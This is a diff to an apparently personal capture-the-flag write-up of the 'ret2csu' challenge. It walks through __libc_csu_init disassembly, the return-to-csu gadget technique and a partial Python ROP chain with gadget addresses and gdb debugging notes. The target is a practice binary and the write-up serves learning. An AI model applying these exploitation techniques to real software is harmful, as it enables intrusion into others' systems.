@@ -84,6 +84,17 @@ I'm being a little cocky and making assumptions based on a quick look at
 assembly. If we can't get the easy win that seems possible, we'll just have to
 try harder.
 
+> [!IMPORTANT]
+> Sadly, I have to eat my words. Thinking back to my exploit for `./pivot`, I
+> thought I could call `ret2win()` with bad args to get its address resolved,
+> then before calling it again from the resolved GOT address, add an offset to a
+> portion past the parameter checks.
+>
+> Have you spotted my obvious error? The initial `ret2win(1, 2, 3)` results in
+> an `exit(1)`. Execution terminates, so we'll never get the chance to jump into
+> later. We do need to pass the correct parameters and -- not knowing its
+> runtime address -- call it from the PLT stub.
+
 What gadgets are available? Here is selectively redacted and commented summary
 of things `ropper` found that look promising:
 
@@ -131,3 +142,202 @@ $ ropper -f ret2csu
 
 As was the case with the `./fluff` challenge, we really have to fight to set
 `rax`. Time to commit, push, and sleep on it...
+
+## CSU - What's in a Name?
+
+Since the challenge is called `ret2csu`, I thought the name itself might be a
+hint. I Googled "what is csu in gnu/linux?" Here are selections from the lengthy
+response:
+
+> In GNU/Linux, **CSU** stands for **C Startup (or C Startup Unit)**, the
+> low-level runtime code in the GNU C Library (`glibc`) that prepares a process
+> before `main()` runs and cleans up after it returns.
+>
+> It lives in the `csu/` subdirectory of the glibc source tree and builds into
+> the C runtime startup object files (such as `crt1.o`, `crti.o`, and `crtn.o`)
+> that the compiler driver (`gcc`) automatically links into every executable.
+>
+> If you disassemble older Linux binaries (compiled against glibc 2.33 or
+> earlier), you will see two functions statically linked into the executable
+> from `csu/elf-init.c`: `__libc_csu_init` and `__libc_csu_fini`.
+>
+> **Security implications.** Because `__libc_csu_init` was present in virtually
+> every dynamically linked 64-bit binary at predictable offsets, its assembly
+> instructions became famous in binary exploitation for providing universal ROP
+> (Return-Oriented Programming) gadgets—an exploit technique known as
+> return-to-csu (detailed in this [Black Hat Asia technical paper](https://i.blackhat.com/briefings/asia/2018/asia-18-Marco-return-to-csu-a-new-method-to-bypass-the-64-bit-Linux-ASLR-wp.pdf).
+
+Ah, okay. CSU is another name for the C runtime, the stuff that happens between
+`_start` and `main()` plus some cleanup after `main()` returns. I'll look
+*there* since the available gadgets won't let us place values in `rax` in a
+straightforward manner.
+
+Here are the aforementioned statically linked `init` and `fini` in `objdump`:
+
+```sh
+0000000000400640 <__libc_csu_init>:
+  400640:       41 57                   push   r15
+  400642:       41 56                   push   r14
+  400644:       49 89 d7                mov    r15,rdx
+  400647:       41 55                   push   r13
+  400649:       41 54                   push   r12
+  40064b:       4c 8d 25 9e 07 20 00    lea    r12,[rip+0x20079e]        # 600df0 <__frame_dummy_init_array_entry>
+  400652:       55                      push   rbp
+  400653:       48 8d 2d 9e 07 20 00    lea    rbp,[rip+0x20079e]        # 600df8 <__do_global_dtors_aux_fini_array_entry>
+  40065a:       53                      push   rbx
+  40065b:       41 89 fd                mov    r13d,edi
+  40065e:       49 89 f6                mov    r14,rsi
+  400661:       4c 29 e5                sub    rbp,r12
+  400664:       48 83 ec 08             sub    rsp,0x8
+  400668:       48 c1 fd 03             sar    rbp,0x3
+  40066c:       e8 5f fe ff ff          call   4004d0 <_init>
+  400671:       48 85 ed                test   rbp,rbp
+  400674:       74 20                   je     400696 <__libc_csu_init+0x56>
+  400676:       31 db                   xor    ebx,ebx
+  400678:       0f 1f 84 00 00 00 00    nop    DWORD PTR [rax+rax*1+0x0]
+  40067f:       00
+  400680:       4c 89 fa                mov    rdx,r15
+  400683:       4c 89 f6                mov    rsi,r14
+  400686:       44 89 ef                mov    edi,r13d
+  400689:       41 ff 14 dc             call   QWORD PTR [r12+rbx*8]
+  40068d:       48 83 c3 01             add    rbx,0x1
+  400691:       48 39 dd                cmp    rbp,rbx
+  400694:       75 ea                   jne    400680 <__libc_csu_init+0x40>
+  400696:       48 83 c4 08             add    rsp,0x8
+  40069a:       5b                      pop    rbx
+  40069b:       5d                      pop    rbp
+  40069c:       41 5c                   pop    r12
+  40069e:       41 5d                   pop    r13
+  4006a0:       41 5e                   pop    r14
+  4006a2:       41 5f                   pop    r15
+  4006a4:       c3                      ret
+  4006a5:       90                      nop
+  4006a6:       66 2e 0f 1f 84 00 00    cs nop WORD PTR [rax+rax*1+0x0]
+  4006ad:       00 00 00
+
+00000000004006b0 <__libc_csu_fini>:
+  4006b0:       f3 c3                   repz ret
+```
+
+### __libc_csu_init
+
+Originally I was going to spill a lot of ink sharing my inchoate thoughts on
+how one *might* utilize `__libc_csu_init`. I ran the binary through `ldd`. For
+comparison I wrote a "Hello, world" program, compiled it with my system `gcc`
+and `glibc` to verify it didn't have `__libc_csu_init` (it didn't).
+
+Then, it happened, my eyes landed on this particular section:
+
+```sh
+  400680:       4c 89 fa                mov    rdx,r15
+  400683:       4c 89 f6                mov    rsi,r14
+  400686:       44 89 ef                mov    edi,r13d
+  400689:       41 ff 14 dc             call   QWORD PTR [r12+rbx*8]
+  40068d:       48 83 c3 01             add    rbx,0x1
+```
+
+This isn't a ROP gadget in the classical sense of "instruction sequence ending
+in `ret`." It doesn't need to be. Assuming we can pop arbitrary values into the
+relevant source registers (pretty sure we can) we can call an arbitrary function
+with up to three arbitrary parameters. That is four birds with one stone. :rock:
+:bird: :bird: :bird: :bird:
+
+> [!TIP]
+> This crystalized an important principle in my budding exploit developer brain:
+> **Your final gadget in the chain doesn't need to end in `ret`.**
+
+There remains a wrinkle: `edi` is a 32-bit register, not 64-bit. Moving forward,
+we'll aim to call `ret2win(0xdeadbeef, 0xcafebabecafebabe, 0xd00df00dd00df00d)`
+-- only 4 bytes away from a correct solution -- and iterate on that.
+
+### __libc_csu_fini
+
+I asked Google what `repz` did. Since it repeats an instruction until the
+counter register is 0, I first thought `__libc_csu_fini` would be a clever way
+to zero out `rcx`. Then I read further down into Google's answer and saw that
+`repz ret` is a special case. It doesn't loop. Something arcane about a two
+byte `ret` dodges a branch-prediction penalty. Yada, yada, yada...
+
+## Two Out of Three Ain't Bad
+
+I successfully placed the expected parameters into `edi`, `rsi`, and `rdx` with
+a chain like this:
+
+```python3
+def rop_chain() -> bytes:
+    """Generate a ROP chain to exploit ret2csu."""
+
+    offset: int = 40                    # assumed
+
+    ret2win_plt = p64(0x400510)         # objdump -d
+    pop_r13_to_15 = p64(0x40069e)       # ropper
+    super_gadget = p64(0x400680)        # inside __libc_csu_init
+    # r13d will move into edi (param 1)
+    # r14 will move into rsi (param 2)
+    # r15 will move into rdx (param 3)
+
+    param1 = p64(0xdeadbeefdeadbeef)
+    param2 = p64(0xcafebabecafebabe)
+    param3 = p64(0xd00df00dd00df00d)
+
+    ret2win_offset = p64(0x99)          # objdump + calc
+    bypass_checks = p64(0x99 + 0x122)   # 0xaf5 - 0x9d3
+    payload: bytes = b"R" * offset      # R for ret2csu
+    payload += (
+        # Setup the 3 registers that get moved into edi, rsi, rdx
+        pop_r13_to_15 + param1 + param2 + param3 +
+        # Call the amazing gadget from __libc_csu_init
+        super_gadget
+    )
+```
+
+What I expected to see was a print statement from `ret2win()` that I passed it
+the wrong parameters, since the high order bytes in `rdi` were NULLs rather than
+`deadbeef`. Instead I got a segfault.
+
+I forgot to account for:
+
+```txt
+  400689:       41 ff 14 dc             call   QWORD PTR [r12+rbx*8]
+```
+
+Looking back through my `gdb` session, `rbx` is 0, but I should have set `r12`
+to the `.plt` stub for `ret2win`.
+
+After placing the `0x400510` into `r12`, it still segfaulted at the `call`
+instruction at `0x400689`. Oh. The `QWORD PTR []` indicates that it will
+dereference what's at that address. We want `r12` to be something that points
+to `0x400510`, not the value `0x400510` itself.
+
+What points to PLT entries? The GOT does before a given function is resolved.
+I'll try placing `ret2win`'s `.got.plt` address into `r12` and see what
+happens...
+
+Boom! I've never been so happy to see "Incorrect parameters". I just need to
+fix the upper-half of `rdi` and this sucker should spit out a flag.
+
+I added a `pop rdi; ret` gadget to fill in the entire value of `rdi` at the
+beginning of the ROP chain. Then I stepped through `gdb` in horror as the
+wicked `mov edi,r13d` instruction zeroed out the upper 32-bits. :skull: What's
+that called? "Sign extension," maybe?
+
+This is frustrating. For a challenge called `ret2csu`, it seems likely that a
+powerful gadget in `__lib_csu_init` would be the way to solve it. And yet the
+final instruction before the call breaks things. We can pass nearly arbitrary
+parameters to a function in this manner, but not a 64-bit value where the upper
+32-bits matter.
+
+Do we have alternate ways of populating `rsi` and `rdx` that don't require us to
+trigger that `mov edi,r13d` nonsense?
+
+```sh
+0x00000000004006a1: pop rsi; pop r15; ret;
+```
+
+For `rsi`, yes. We can't set `rdx` without breaking `rdi`. Can we use the
+nice gadget to set `rdx`, but then call something innocuous, tweak the
+other two registers, and *then* call `ret2win` with all three correct
+parameters?
+
+Is there a location in the binary that contains a pointer to some throw away
+function or perhaps just a `ret`?
